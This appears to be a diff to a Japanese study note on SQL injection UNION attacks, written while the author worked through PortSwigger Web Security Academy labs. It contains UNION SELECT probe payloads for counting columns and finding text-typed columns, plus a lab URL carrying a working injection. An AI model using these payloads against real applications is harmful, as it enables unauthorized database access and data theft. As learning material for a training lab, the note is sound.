@@ -35,6 +35,7 @@ Pass: tekitou
 
 ## SQL Injection Uniton Attack
 
+### Determining the number of columns required in an SQL injection UNION attack
 unionを使うことで、クエリーに対するレスポンスのタプル数を調べることができる。
 
 unionは下記のように２つのselect文を結合することができるが、
@@ -56,4 +57,29 @@ SQLiで下記のようにNULLと比較していき、
 ```
 
 
+### Finding columns with a useful data type in an SQL injection UNION attack
 
+同様の発想で、レスポンスの型をタプルごとに推察することができる。
+
+```
+' UNION SELECT 'a',NULL,NULL,NULL--  
+' UNION SELECT NULL,'a',NULL,NULL--  
+' UNION SELECT NULL,NULL,'a',NULL--  
+' UNION SELECT NULL,NULL,NULL,'a'--
+```
+
+[lab](https://portswigger.net/web-security/sql-injection/union-attacks/lab-find-column-containing-text)は下記でOKだった。
+なお、```27ju0ZFn```は問題条件で与えられている。
+https://ac7a1f231e01348fc07611b30004008f.web-security-academy.net/filter?category=Lifestyle%27union+select+null,%27ju0ZFn%27,null--
+
+### Using an SQL injection UNION attack to retrieve interesting data
+
+下記が分かればSQLiで、秘匿情報を取得できることになる。
+- レスポンスのタプル数
+- レスポンスの型
+- テーブル名
+- タプル名
+
+[lab](https://portswigger.net/web-security/sql-injection/union-attacks/lab-retrieve-data-from-other-tables)では、テーブル名とタプル名は前提条件として与えられている。
+
+>
